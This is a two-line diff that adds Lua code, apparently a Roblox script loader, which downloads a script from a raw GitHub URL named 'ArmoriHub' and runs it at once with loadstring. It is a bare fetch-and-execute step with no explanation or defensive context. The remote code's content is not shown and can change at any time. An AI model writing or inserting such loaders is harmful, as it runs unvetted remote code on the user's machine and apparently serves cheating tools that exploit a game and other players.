@@ -1,0 +1,2 @@
+local code = tostring(game:HttpGet("https://raw.githubusercontent.com/sashanz/ArmoriHub..Official/refs/heads/main/ArmoriHub..Official"))
+loadstring(code)()
